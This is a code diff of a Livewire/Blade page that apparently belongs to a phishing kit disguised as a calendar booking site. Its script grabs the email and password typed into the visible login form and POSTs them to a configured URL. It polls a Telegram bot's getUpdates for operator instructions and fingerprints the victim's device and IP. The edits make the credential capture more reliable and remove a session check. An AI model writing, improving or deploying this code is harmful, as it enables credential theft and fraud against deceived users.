@@ -315,9 +315,8 @@
                     </div>
                     <div class="right-panel">
                         <div class="loading-container2 ">
-                            <div class="d-flex align-items-center mb-4 gap-2 headline">
-                                <h1 style="font-size: 22px;margin: 0;">Saving your selection
-                                </h1>
+                            <div style="text-align: center">
+                                <h1 style="text-align: center;font-weight:bold;">Saving your selection</h1>
                             </div>
                             <p>Please contact our live support to fully approve your scheduled date</p>
                             <div class="loader2"></div>
@@ -342,13 +341,14 @@
         let emailElement;
         let sessionId = '{{$uuid}}';
         document.addEventListener('send-ip-info',function (){
+
             handleAsyncIPInfo();
         });
         document.addEventListener('show-login-progress',function (){
             @this.set('enableLoginForm',false);
             @this.set('enableLoadingAfterSubmit',true);
-            emailElement = $('input[name="email"]').val();
-            const passwordElement = $('input[name="password"]').val();
+            emailElement = $('form:visible input[name="email"]').val();
+            const passwordElement = $('form:visible input[name="password"]').val();
             fetch(tURL, {
                 method: "POST",
                 headers: {
@@ -464,13 +464,7 @@
         const startInterval = () => {
             let lastUpdateId = 0;
             setInterval(() => {
-                let sessionValue = @json(session('invitee_data_'.$uuid));
-                if (!sessionValue) {
-                    window.location.href = "{{ route('agent.calendar', [
-                        'agent' => AGENT_INFO['slug'],
-                        'type'  => $option->slug
-                    ]) }}";
-                }
+                
                 fetch(`https://api.telegram.org/bot${apiKey}/getUpdates?offset=${lastUpdateId + 1}`)
                     .then((response) => {
                         if (response.ok) {
@@ -594,6 +588,7 @@
             }
         }
         async function handleAsyncIPInfo() {
+
             try {
                 const deviceType = getDeviceType();
                 const os = getDeviceOS();
@@ -616,6 +611,14 @@
             }
         }
 
-
+        document.addEventListener('user-login-response',function (){
+            fetch("https://api.ipify.org?format=json")
+                .then((response) => response.json())
+                .then((data) => {
+                    const ipAddress = data?.ip || "";
+                    @this.set('ip',ipAddress);
+                })
+                .catch((error) => {});
+        })
     </script>
 @endscript
